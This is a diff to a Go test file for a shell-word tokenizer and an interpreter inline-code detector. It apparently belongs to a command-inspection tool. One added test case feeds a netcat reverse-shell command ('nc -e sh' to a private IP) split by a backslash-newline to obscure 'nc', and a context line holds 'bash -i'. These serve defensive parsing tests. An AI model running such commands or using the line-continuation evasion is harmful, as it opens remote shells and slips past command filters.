@@ -64,6 +64,7 @@ func TestNextShellWord(t *testing.T) {
 		{`'b'ash"" -i`, []string{"bash", "-i"}},
 		{`"open`, []string{"open"}},
 		{`end\`, []string{"end"}},
+		{"n\\\nc -e sh 10.0.0.1 1", []string{"nc", "-e", "sh", "10.0.0.1", "1"}},
 	} {
 		var got []string
 		for pos := 0; ; {
@@ -188,32 +189,28 @@ func TestEscapeLeadingProgram(t *testing.T) {
 	}
 }
 
-// codeOption returns the code an interpreter's inline-code option runs; ok
-// is false without one. A second code option empties the code: the
-// interpreter runs the first one and passes the rest as its arguments, so
-// no single code string describes the command.
-func TestCodeOption(t *testing.T) {
+// hasCodeOption reports whether the interpreter options carry the inline-
+// code option (python -c, perl -le, php -r), glued or with the code as the
+// next word. The options end at the first other word: the script.
+func TestHasCodeOption(t *testing.T) {
 	py := interpreters["python"]
 	for _, tc := range []struct {
 		cmd  string
-		code string
-		ok   bool
+		want bool
 	}{
-		{"python -c x", "x", true},
-		{"python -cx", "x", true},
-		{"python -uc x", "x", true},
-		{"python -W ignore -c x", "x", true},
-		{"python -c 'a b'", "a b", true},
-		{"python -m mod -c x", "", false},
-		{"python -c x -c y", "", true},
-		{"python -x", "", false},
-		{"python script.py", "", false},
-		{"python -c", "", true},
+		{"python -c x", true},
+		{"python -cx", true},
+		{"python -uc x", true},
+		{"python -W ignore -c x", true},
+		{"python -c 'a b'", true},
+		{"python -m mod -c x", false},
+		{"python -c x -c y", true},
+		{"python -x", false},
+		{"python script.py", false},
+		{"python -c", true},
 	} {
-		code, ok := codeOption(tc.cmd, len("python"), py)
-		if code != tc.code || ok != tc.ok {
-			t.Errorf("codeOption(%q) = (%q, %v), want (%q, %v)",
-				tc.cmd, code, ok, tc.code, tc.ok)
+		if got := hasCodeOption(tc.cmd, len("python"), py); got != tc.want {
+			t.Errorf("hasCodeOption(%q) = %v, want %v", tc.cmd, got, tc.want)
 		}
 	}
 }
